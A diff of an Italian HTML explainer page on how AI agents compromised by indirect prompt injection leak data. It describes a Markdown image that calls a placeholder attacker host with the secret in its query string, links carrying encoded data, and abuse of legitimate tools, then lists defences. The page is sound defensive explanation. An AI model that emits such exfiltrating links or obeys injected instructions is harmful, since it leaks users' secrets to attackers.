@@ -1,5 +1,5 @@
 <!DOCTYPE html>
-<!-- @fabgpt-provenance | Fabrizio Salmi | https://chat.fabriziosalmi.com/ | path:q/esfiltrazione-dati-tramite-agenti-ai/index.html | fp:9df72aebf1204bdd -->
+<!-- @fabgpt-provenance | Fabrizio Salmi | https://chat.fabriziosalmi.com/ | path:q/esfiltrazione-dati-tramite-agenti-ai/index.html | fp:c4ca625b1c81cf1a -->
 <html lang="it" data-base="../../">
 <head>
 <meta charset="UTF-8">
@@ -60,7 +60,7 @@
     <div class="page-meta">
       <span class="page-meta-badge vert"><svg class='glyph' viewBox='0 0 24 24' width='22' height='22' aria-hidden='true' fill='none' stroke='var(--accent)' stroke-width='1.7' stroke-linecap='round' stroke-linejoin='round'><circle cx='12' cy='12' r='3'/><path d='M12 3v3M12 18v3M3 12h3M18 12h3M6 6l2 2M16 16l2 2M18 6l-2 2M8 16l-2 2'/></svg> <span>AI e LLM</span></span>
       <span class="page-meta-badge"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" style="vertical-align:-2px"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg> 2 min lettura</span>
-      <span class="page-meta-badge"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" style="vertical-align:-2px"><polyline points="20 6 9 17 4 12"/></svg> Runbook verificato</span>
+      
     </div>
     
     <div class="answer" id="page-answer" itemprop="articleBody"><p>Un agente compromesso via <a href="../direct-e-indirect-prompt-injection/">indirect prompt injection</a> deve poi <em>far uscire</em> i dati che ruba; e le vie sono più subdole di una connessione di rete evidente. I canali laterali documentati:</p><ul><li><strong>rendering Markdown / immagini</strong>: l&#x27;attaccante induce l&#x27;agente a generare un&#x27;immagine Markdown <code>![](https://server-attaccante.com/leak?dati=SEGRETO)</code>; quando l&#x27;interfaccia <strong>renderizza</strong> l&#x27;immagine, il browser della vittima fa la richiesta a quell&#x27;URL, <strong>esfiltrando i dati nella query string</strong>. La vittima vede solo un&#x27;immagine rotta; l&#x27;attaccante ha ricevuto il segreto. È uno degli attacchi più eleganti e ha colpito assistenti reali</li><li><strong>link cliccabili</strong> con dati codificati nell&#x27;URL, che l&#x27;utente clicca inconsapevolmente</li><li><strong>chiamate a tool</strong> legittimi piegate all&#x27;esfiltrazione (un tool che &quot;cerca sul web&quot; usato per spedire dati nella query)</li></ul><p>Le difese, a livello di prodotto e di architettura:</p><ul><li><strong>sanitizzare l&#x27;output</strong>: non renderizzare immagini/link verso domini arbitrari, allowlist dei domini, disabilitare il caricamento automatico di risorse esterne nelle risposte</li><li><strong>egress control</strong> sui tool dell&#x27;agente (<a href="../secure-web-gateway-self-hosted/">niente chiamate verso domini non fidati</a>)</li><li><strong><a href="../come-si-limita-un-agente-ai/">permessi minimi</a></strong>: l&#x27;agente non deve avere accesso <em>sia</em> ai dati sensibili <em>sia</em> alla capacità di comunicare con l&#x27;esterno senza controlli</li></ul><p>È un promemoria che la sicurezza degli agenti non finisce al prompt: <a href="../sicurezza-del-rag-e-dei-vector-database/">ciò che l&#x27;agente legge</a> può ordinargli di agire, e <a href="../firewall-semantici-e-guardrail-runtime/">come il suo output viene renderizzato</a> può essere il canale di fuga. Superficie nuova, principi vecchi: valida gli input, controlla gli output, minimizza i privilegi.</p></div>
@@ -113,4 +113,4 @@
 <script src="../../palette.js?v=8fe03708" defer></script>
 </body>
 </html>
-<!-- @fabgpt-provenance-end | path:q/esfiltrazione-dati-tramite-agenti-ai/index.html | fp:9df72aebf1204bdd | https://chat.fabriziosalmi.com/ -->
+<!-- @fabgpt-provenance-end | path:q/esfiltrazione-dati-tramite-agenti-ai/index.html | fp:c4ca625b1c81cf1a | https://chat.fabriziosalmi.com/ -->
